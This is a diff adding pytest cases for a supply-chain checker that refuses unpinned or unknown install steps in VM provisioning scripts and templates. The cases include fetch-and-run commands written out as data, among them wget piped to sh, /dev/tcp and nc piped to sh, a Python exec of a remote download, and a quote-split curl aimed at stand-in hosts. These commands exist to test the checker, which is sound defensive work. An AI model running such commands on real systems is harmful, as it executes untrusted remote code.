@@ -14,6 +14,8 @@ import gitrepo
 import pytest
 import yaml
 
+from knight import layout
+
 REPO = Path(__file__).resolve().parents[1]
 FIXTURE = REPO / "tests" / "fixtures" / "pins"
 
@@ -135,6 +137,146 @@ def test_a_release_tag_with_a_word_before_its_version_is_a_fixed_version():
         ("gvisor", "google/gvisor", "release-20261019.0", "")]
 
 
+GVISOR_URL = "https://github.com/gvisor/gvisor/releases/download/release-20261214.0/gvisor-aarch64.tar.bz2"
+FETCH, HELD = f"curl -fsSL -o /root/gvisor.tar.bz2 {GVISOR_URL}", f'echo "{"1" * 64}  /root/gvisor.tar.bz2" | sha256sum -c -'
+UNPACK, CLEAN = "tar -xjf /root/gvisor.tar.bz2 --no-same-owner --no-same-permissions -C /usr/bin runsc gvisor-bin", "rm -f /root/gvisor.tar.bz2"
+REGISTER = '    "runsc": {"path": "/usr/bin/runsc", "runtimeArgs": ["--platform=systrap"]}'
+SIX = [FETCH, HELD, UNPACK, CLEAN, "mkdir -p /etc/docker", REGISTER, "systemctl restart docker", "runsc --version"]
+
+
+def why(name):
+    """The words of a refusal by their name. By the name alone on the code before, so a test falls there because the line passed."""
+    return getattr(pins, name, name)
+
+
+def machine(tmp_path, *lines, name="sandbox/vm/setup.sh"):
+    """What the check says of a repository whose one file belongs to a virtual machine: each line that is refused, and why."""
+    gitrepo.init(tmp_path)
+    (tmp_path / name).parent.mkdir(parents=True)
+    (tmp_path / name).write_text("".join(f"{line}\n" for line in lines))
+    gitrepo.stage(tmp_path, name)
+    return [(p.line, p.problem) for p in pins.discover(tmp_path) if p.problem]
+
+
+@pytest.mark.parametrize("lines", [
+    SIX,
+    ["apt-get update -q", "apt-get install -y -q ca-certificates curl gnupg", "apt-get clean"],
+    ["apt-get install -y -q docker-ce=5:29.9.3-1~ubuntu.24.04~noble containerd.io=2.4.2-4~ubuntu.24.04~noble uidmap"],
+    ["curl -fsSL https://download.docker.com/linux/ubuntu/gpg | gpg --dearmor --yes -o /etc/apt/keyrings/docker.gpg"],
+    [f"docker pull alpine:3.24@{D1}", f'as_user docker --host "$sock" pull example/shop:v1.0.0@{D2}', "docker info", "systemctl restart docker",
+     "for path in /run/docker.sock /run/containerd/containerd.sock; do", 'usermod -aG docker "${SUDO_USER:?run through sudo}"',
+     '      "$docker" --host "unix://$sock" load -i "$work/image.tar" >/dev/null || die "docker load failed for $file"'],
+    ["# curl https://example.test/x, apt-get install runsc and gVisor stand in a comment", "echo done"],
+], ids=["gvisor", "ubuntu", "docker", "key", "images", "comment"])
+def test_the_known_lines_of_a_machines_script_pass(tmp_path, lines):
+    assert machine(tmp_path, *lines) == []
+
+
+# Each of these passed a check that looked for the ways that are wrong.
+@pytest.mark.parametrize("line", [
+    "apt-get install -y -q docker-ce=5:29.9.3-1~ubuntu.24.04~noble runsc", "apt-get install -y -q runsc=20261214.0", "apt-get install -y -q runsc:arm64",
+    "apt-get install -y -q runsc/release", "(apt-get install -y -q runsc)", "out=$(apt-get install -y -q runsc)", "sh -c 'apt-get install -y -q runsc'",
+    "echo runsc | xargs apt-get install -y -q", "aptitude install -y runsc", "dpkg -i /root/runsc.deb", "snap install runsc", "p=runsc",
+    'echo "deb [arch=arm64] https://storage.googleapis.com/gvisor/releases release main" > /etc/apt/sources.list.d/gvisor.list',
+    "curl -fsSL https://gvisor.dev/archive.key | gpg --dearmor --yes -o /etc/apt/keyrings/gvisor.gpg", "git clone https://github.com/google/gvisor",
+    "curl -fsSL -o /root/gvisor.tar.bz2 https://github.com/google/gvisor/releases/latest/download/gvisor-aarch64.tar.bz2",
+    f"{FETCH} || true", f"  {UNPACK}", "tar -xjf /root/other.tar.bz2 -C /usr/bin runsc", "RunSC --version",
+])
+def test_a_line_that_names_gvisor_and_is_no_known_step_is_refused(tmp_path, line):
+    assert machine(tmp_path, "set -eu", line) == [(2, why("NOT_A_STEP"))]
+
+
+@pytest.mark.parametrize("line", [
+    "apt-get upgrade -y", "apt-get dist-upgrade -y -q", "apt-get install -y -q 'runs*'", "apt-get install -y -q $extra", "apt-get install -y -q docker-ce=*",
+    "apt-get install -y curl \\", "sudo apt install -y curl", "dpkg -i /root/tool.deb", "snap install lxd", "pip3 install requests", "git clone tool",
+    "wget -qO- https://example.test/run | sh", 'curl -fsSL "$url" -o /root/tool', "python3 -c 'fetch(\"https://example.test/x\")'",
+    "curl -fsSL https://download.docker.com/linux/ubuntu/gpg | sh",
+    # Docker's own ways to bring one in, and more installers by name.
+    "docker pull alpine:3.24", f"docker pull alpine:3.24@{D1} && true", "docker cp box:/tool /usr/bin/tool", "docker run --rm alpine:3.24 true",
+    'docker --host "$sock" load -i /root/other.tar', "docker import /root/tool.tar", "go install example.test/tool@latest", "cargo install tool", "gem install tool",
+    'limactl copy tool "$NAME":/usr/bin/tool', '    limactl shell "$NAME" -- sudo sh -s <"$HERE/../other.sh"', '"$limactl_path" shell "$NAME" -- sudo sh -s <"$HERE/other.sh"',
+    "npx tool", "scp host:/tool /usr/bin/tool", "dnf install -y tool", "apk add tool",
+])
+def test_any_other_way_to_bring_a_program_into_a_machine_is_refused(tmp_path, line):
+    assert machine(tmp_path, "set -eu", line) == [(2, why("NOT_KNOWN"))]
+
+
+@pytest.mark.parametrize("lines", [
+    [FETCH, UNPACK, HELD, CLEAN, REGISTER, "runsc --version"], [FETCH, HELD, FETCH, UNPACK, CLEAN, REGISTER, "runsc --version"],
+    [FETCH, UNPACK, CLEAN, REGISTER, "runsc --version"], [FETCH, HELD, "cp /root/other /root/archive", UNPACK, CLEAN, REGISTER, "runsc --version"],
+    [REGISTER, "runsc --version"],
+], ids=["checked-late", "fetched-again", "not-checked", "something-between", "from-nowhere"])
+def test_gvisors_steps_in_another_order_are_refused(tmp_path, lines):
+    # A check that stands there is no check when the archive was unpacked before it.
+    assert machine(tmp_path, *lines) == [(1, why("NOT_IN_ORDER"))]
+
+
+def test_a_docker_package_at_no_version_is_refused_by_its_name(tmp_path):
+    assert machine(tmp_path, "apt-get install -y -q docker-ce containerd.io=2.4.2 docker-ce-cli curl") == [(1, why("NO_VERSION"))] * 2
+
+
+def guest_script(tmp_path, name, change):
+    """What the check says of one of the two real build scripts once `change` has had its text."""
+    was = (REPO / "sandbox" / "vm" / name).read_text(encoding="utf-8")
+    text = change(was)
+    gitrepo.init(tmp_path)
+    (tmp_path / "sandbox" / "vm").mkdir(parents=True)
+    (tmp_path / "sandbox" / "vm" / name).write_text(text)
+    gitrepo.stage(tmp_path, f"sandbox/vm/{name}")
+    return [p.problem for p in pins.discover(tmp_path) if p.problem]
+
+
+# Each of these brings a program in, or writes over the wall, and holds no word a list would look for.
+@pytest.mark.parametrize("line", [
+    "python3 -c \"import urllib.request as u; exec(u.urlopen('ht' + 'tp://192.0.2.1/x').read())\"", 'c""url -o /root/x 192.0.2.1/x', "openssl s_client -quiet -connect 192.0.2.1:443 | sh",
+    "bash -c 'cat </dev/tcp/192.0.2.1/80 | sh'", "nc 192.0.2.1 80 | sh", "perl -MIO::Socket -e 'print 1' | sh", "ctr images pull example.test/tool:1", "docker compose up -d",
+    "cp /root/a /usr/bin/run[s]c", "apt-get install -y -q nmap", "echo done",
+])
+@pytest.mark.parametrize("name", ["provision.sh", "provision-net.sh"])
+def test_a_script_that_builds_a_machine_takes_no_new_line_unread(tmp_path, name, line):
+    [said] = guest_script(tmp_path, name, lambda was: was + line + "\n")
+    assert "is not the one whose lines have their sum in scripts/pins.py GUEST_SCRIPTS" in said and re.search(r"write the new sum, [0-9a-f]{64}$", said)
+
+
+@pytest.mark.parametrize(("change", "holds"), [
+    (lambda was: was, True), (lambda was: was.replace("set -eu", "set -eu\n# a comment, with curl in it\n"), True), (lambda was: was.replace("release-20261214.0", "release-20270104.0"), True),
+    (lambda was: was.replace("docker-ce=5:29.9.3-1~", "docker-ce=5:29.9.4-1~"), True), (lambda was: was.replace("set -eu\n", ""), False),
+    (lambda was: was.replace("alpine:3.24@sha256:b", "alpine:3.24@sha256:a"), False), (lambda was: was.replace("log-driver", "log-opts"), False),
+], ids=["as-it-is", "comment", "release", "version", "a-line-gone", "another-image", "a-word"])
+def test_only_a_version_with_a_record_of_its_own_moves_with_no_new_sum(tmp_path, change, holds):
+    assert (guest_script(tmp_path, "provision.sh", change) == []) is holds
+
+
+TEMPLATE = ["arch: aarch64", "images:", "- location: https://cloud-images.example.test/noble.img", f"  digest: {D1}", "  arch: aarch64", "mounts: []",
+            "containerd: {system: false, user: false}"]
+
+
+@pytest.mark.parametrize(("name", "lines", "want"), [
+    ("sandbox/vm/knight-re.yaml", TEMPLATE, []),
+    ("sandbox/vm/knight-re.yaml", [*TEMPLATE, "provision:", "- mode: system", "  script: echo hello"], [(8, "NOT_A_KEY")]),
+    ("sandbox/vm/other.yaml", [*TEMPLATE, "base: template://docker"], [(8, "NOT_A_KEY")]),
+    ("sandbox/vm/knight-re.yaml", [*TEMPLATE, "probes:", "- script: echo hello"], [(8, "NOT_A_KEY")]),
+    ("sandbox/vm/knight-re.yaml", [*TEMPLATE, "dns: [runsc.example.test]"], [(8, "NOT_A_STEP")]),
+    ("sandbox/vm/knight-re.yaml", [*TEMPLATE[:5], "mounts: [{location: ~}]", TEMPLATE[6]], [(6, "A_DOOR")]),
+    ("sandbox/vm/knight-re.yaml", [*TEMPLATE[:6], "containerd: {system: true, user: false}"], [(7, "A_DOOR")]),
+    ("sandbox/vm/knight-re.yaml", [*TEMPLATE[:3], *TEMPLATE[4:]], [(2, "A_DOOR")]),
+    ("sandbox/vm/knight-re.yaml", TEMPLATE[:5], [(1, "A_DOOR"), (1, "A_DOOR")]),
+    ("sandbox/vm/knight-re.yaml", [*TEMPLATE[:5], "  kernel: {location: https://example.test/kernel}", *TEMPLATE[5:]], [(2, "A_DOOR")]),
+    ("sandbox/vm/probes/new.sh", ["apt-get install -y nmap"], [(1, "NOT_KNOWN")]),
+    ("sandbox/vm/run.sb", ["; gVisor in a comment", "(allow default)"], []),
+    ("sandbox/vm/setup", ["curl https://example.test/runsc"], [(1, "NOT_A_STEP")]),
+], ids=["template", "provision", "base", "probes", "template-names-it", "mount", "containerd", "no-digest", "left-to-lima", "kernel", "probe", "profile", "no-suffix"])
+def test_every_file_of_a_machine_is_read_its_template_too(tmp_path, name, lines, want):
+    assert machine(tmp_path, *lines, name=name) == [(n, why(said)) for n, said in want]
+
+
+def test_the_daily_look_reads_the_gvisor_of_the_sealed_machine():
+    [pin] = [p for p in pins.discover(REPO) if p.file.startswith("sandbox/vm/")]
+    assert (pin.file, pin.kind, pin.upstream, pin.pinned) == ("sandbox/vm/provision.sh", "release", "gvisor/gvisor", True) and pin.version.startswith("release-")
+    page = (REPO / "docs" / "tool-freshness.md").read_text(encoding="utf-8")
+    assert "the gVisor release `sandbox/vm/provision.sh` names" in page
+
+
 def test_a_bare_arg_in_a_stage_keeps_the_global_default(tmp_path):
     gitrepo.init(tmp_path)
     (tmp_path / "b").mkdir()
@@ -145,6 +287,43 @@ def test_a_bare_arg_in_a_stage_keeps_the_global_default(tmp_path):
     got = [(p.line, p.ref, p.pinned) for p in pins.discover(tmp_path)]
     assert got == [(2, f"example/base:1.0.0@{D1}", True), (4, f"example/base:1.0.0@{D1}", True),
                    (6, f"example/base:1.0.0@{D1}", True)]
+
+
+LOCKED = {"ghidra": '{"tool":"ghidra","version":"12.2"}', "re-identify": '{"tool":"re-identify","version":"1.0.0"}'}
+TRUST = "rows:\n  - {tool: ghidra, cooldown_days: 7}\n  - {tool: re-identify, cooldown_days: 9}\n"
+
+
+def locked_tree(root, locks, trust=TRUST):
+    gitrepo.init(root)
+    for name, text in {**{f"{layout.place(folder)}/tool.lock": text for folder, text in locks.items()}, "config/supply/trust.yaml": trust}.items():
+        (root / name).parent.mkdir(parents=True, exist_ok=True)
+        (root / name).write_text(text)
+        gitrepo.stage(root, name)
+    return [(p.name, p.version, p.release_tag, p.wait, p.problem) for p in pins.lock_pins(root)]
+
+
+def test_a_tool_with_a_release_list_is_read_from_its_lock_and_waits_as_its_trust_row_says(tmp_path):
+    assert locked_tree(tmp_path / "both", LOCKED) == [("ghidra", "12.2", "Ghidra_{}_build", 7, ""), ("LIEF", "1.0.0", "{}", 9, "")]
+    # A tree that holds neither folder has nothing to follow.
+    assert locked_tree(tmp_path / "none", {}) == []
+
+
+def test_each_tool_with_a_release_list_is_followed_from_its_lock_in_this_repository():
+    """Looked for in an old place, the locks were not found and nothing said so: no new release would have been named."""
+    assert all(layout.place(folder) == f"{pins.CONTAINERS}/{folder}" for folder in pins.RELEASE_LISTS)
+    assert {p.file for p in pins.lock_pins()} == {f"{layout.place(folder)}/tool.lock" for folder in pins.RELEASE_LISTS}
+
+
+@pytest.mark.parametrize(("lock", "trust", "why"), [
+    ("no JSON", TRUST, "its tool lock cannot be read"),
+    ('{"tool":"ghidra"}', TRUST, "its tool lock names no version of numbers"),
+    ('{"tool":"ghidra","version":"latest"}', TRUST, "its tool lock names no version of numbers"),
+    (LOCKED["ghidra"], "rows: []\n", "its trust row names no whole number of days a release waits"),
+    (LOCKED["ghidra"], "rows:\n  - {tool: ghidra, cooldown_days: true}\n", "its trust row names no whole number of days a release waits"),
+], ids=["lock", "no-version", "word", "no-row", "no-days"])
+def test_a_tool_that_cannot_be_followed_says_why_and_is_no_pin(tmp_path, lock, trust, why):
+    [(name, _, _, _, problem)] = locked_tree(tmp_path, {"ghidra": lock}, trust)
+    assert name == "ghidra" and problem == f"not followed: {why}"
 
 
 def test_only_images_a_build_starts_from_or_copies_are_base_images(tree):
@@ -430,21 +609,23 @@ def test_every_pip_install_in_the_real_repository_is_hashed():
     # two jobs, x64 and arm64; garak's two, its build backend and then its requirements; Snyk
     # Agent Scan's one; and PyRIT's two, its build backend and then its requirements;
     # the recording relay's one, h11 alone; and the disguised crawl's one,
-    # its hashed wheels.
+    # its hashed wheels; and re-identify's one, LIEF alone.
     assert sorted({i.file for i in installs}) == [".github/workflows/ci.yml", ".github/workflows/image-arch.yml",
                                                   ".github/workflows/milestone-macos.yml",
                                                   ".github/workflows/milestone-windows.yml",
                                                   ".github/workflows/tool-freshness.yml",
                                                   ".github/workflows/workflow-guard.yml", "containers/agent-scan/Dockerfile",
                                                   "containers/browser-signin/Dockerfile", "containers/browser/Dockerfile", "containers/crawler/Dockerfile", "containers/garak/Dockerfile",
-                                                  "containers/pyrit/Dockerfile", "containers/stealth/Dockerfile", "sandbox/proxy/Dockerfile"]
+                                                  "containers/pyrit/Dockerfile", "containers/re-identify/Dockerfile", "containers/stealth/Dockerfile", "sandbox/proxy/Dockerfile"]
     # Twenty-seven: the fourth unit shard brought two, and PyRIT two. Thirty since
     # the fourth lab job, lab-4, brought one, thirty-one with the browser's one,
     # and thirty-two since the fifth lab job, lab-5, brought one,
     # thirty-three with the recording relay's one, thirty-four with the disguised crawl's one,
     # thirty-five with the signed-in browser's one, the browser's own over again, thirty-six with the sixth lab job's one,
-    # and thirty-eight with the milestone macOS workflow's two, the dev requirements and the Semgrep environment.
-    assert len(installs) == 38
+    # and thirty-eight with the milestone macOS workflow's two, the dev requirements and the Semgrep environment;
+    # thirty-nine with re-identify's one, LIEF alone, and forty-one with the freshness workflow's arm64 check, whose two are the
+    # check job's.
+    assert len(installs) == 41
 
 
 def apk(root, rel, text):
